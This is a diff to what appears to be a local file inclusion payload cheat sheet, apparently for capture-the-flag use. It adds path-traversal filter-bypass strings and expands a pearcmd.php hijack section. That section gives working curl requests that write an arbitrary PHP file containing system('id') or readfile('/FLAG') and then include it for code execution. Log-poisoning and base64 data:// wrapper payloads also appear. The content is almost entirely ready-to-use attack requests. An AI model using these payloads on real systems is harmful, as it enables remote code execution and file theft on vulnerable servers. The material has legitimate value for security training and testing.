@@ -6,7 +6,8 @@
 ../../../../etc/hostname            # non-sensitive marker; prefer over /etc/passwd
 ..%2f..%2f..%2fetc/hostname         # URL-encoded
 ..%252f..%252f                      # double-encoded
-....//....//                        # filter bypass (strip-once)
+....//....//                        # filter bypass (strip-once ../  only)
+.....///.....///                    # filter bypass (strip ../  THEN ./ — the residual ../ from ....// is eaten by the ./ pass; five dots + three slashes survives both)
 %2e%2e/                             # encoded dot
 /var/www/....//....//etc/hostname   # absolute + traversal
 ```
@@ -220,10 +221,17 @@ curl -s HOST -A '<?php echo "RS7F3Q"; ?>'                    # then include /pro
 data://text/plain;base64,PD9waHAgZWNobyAnUlM3RjNRJzsgPz4=   # base64 of <?php echo 'RS7F3Q'; ?>
 
 # 10. PEARCMD.PHP HIJACK  (no allow_url_include needed; works with prefix-forced sinks)
-#   If /usr/local/lib/php/pearcmd.php exists (Debian/Ubuntu PHP packages), include it with
-#   query-string arguments to write an arbitrary PHP file, then include that file:
-curl -s "HOST/vuln.php?id=../../../../usr/local/lib/php/pearcmd.php&+-c+/tmp/rs.php+-d+man_dir=<?=system('id')?>+-s+"
-curl -s "HOST/vuln.php?id=../../../../tmp/rs.php"             # execute the written payload
+#   If /usr/local/lib/php/pearcmd.php exists (Debian/Ubuntu PHP packages) AND register_argc_argv=On,
+#   include it with query-string arguments to write an arbitrary PHP file, then include that file.
+#   Two payload forms — config-create (simpler) or -c/-d (man_dir injection):
+#   FORM A: config-create (the root path embeds the PHP payload in the generated pear config file):
+curl -s "HOST/vuln.php?id=LFI_PATH_TO_PEARCMD&+config-create+/<?=readfile('/FLAG')?>+/var/www/html/posts/x.php"
+#   FORM B: -c/-d man_dir injection:
+curl -s "HOST/vuln.php?id=LFI_PATH_TO_PEARCMD&+-c+/tmp/rs.php+-d+man_dir=<?=system('id')?>+-s+"
+#   Then include the written file:
+curl -s "HOST/vuln.php?id=x.php"                              # (or /tmp/rs.php via traversal)
+#   KEY: avoid + (space) INSIDE the PHP payload — pearcmd splits argv on +.
+#   Use readfile('/FLAG') or file_get_contents() (no spaces) instead of system('cat /FLAG').
 ```
 
 ---
